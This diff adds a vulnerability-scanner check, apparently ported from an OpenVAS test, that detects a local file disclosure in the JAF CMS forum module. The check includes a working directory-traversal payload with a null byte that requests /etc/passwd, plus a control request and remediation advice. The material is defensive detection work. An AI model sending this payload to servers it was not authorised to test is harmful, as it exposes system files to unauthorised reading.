@@ -1,0 +1,118 @@
+# JAF CMS <= 4.0 RC2 module/forum/main.php website parameter file disclosure (no CVE)
+#
+# main.php builds an include path from the website parameter, so
+# module/forum/main.php?website=../../../../etc/passwd%00 (null byte ends the added suffix) shows /etc/passwd.
+#
+# Detection (QoD 75): main.php must answer 200, and the traversal to /etc/passwd must return a passwd entry.
+# Control: the same request for a file that cannot exist must not, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_jaf_44664.nasl (GPL-2.0-only). Improvement over the NVT:
+# nonexistent-file control.
+uid: 1413e93b-bf01-49b6-9552-e5c76edeb506
+name: "JAF CMS forum main.php website parameter local file disclosure"
+description: |
+  The forum module of JAF CMS 4.0 RC2 and earlier uses the website parameter of module/forum/main.php as part of a
+  file path without sanitising it, which lets anyone read local files with a directory traversal.
+
+  This check requests module/forum/main.php under /jaf, /cms and the web root, then sets website to a traversal to
+  /etc/passwd ended by a null byte and reports the application when the reply holds a passwd entry. The same
+  request for a file that cannot exist must not return one, so catch-all servers are not reported.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [jaf, jaf-cms, lfi, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/jaf", "/cms", ""]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/module/forum/main.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "page.status == 200"
+    path: "{{dir}}/module/forum/main.php?website=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.body) == "string" { r.body } else { "" };
+      #{ ok: page.status == 200 && r.status == 200 && ereg("root:.*:0:[01]:", b) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/module/forum/main.php?website=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/{{g.ctl}}%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:[01]:", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "JAF CMS forum main.php website parameter local file disclosure"
+        description: "The website parameter of module/forum/main.php with a traversal to /etc/passwd returned a passwd entry, while the same request for a file that does not exist did not."
+        remediation: "Update JAF CMS or remove the forum module, and block direct access to module/ for untrusted clients."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/module/forum/main.php?website=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00 included the file"
+      stop: true
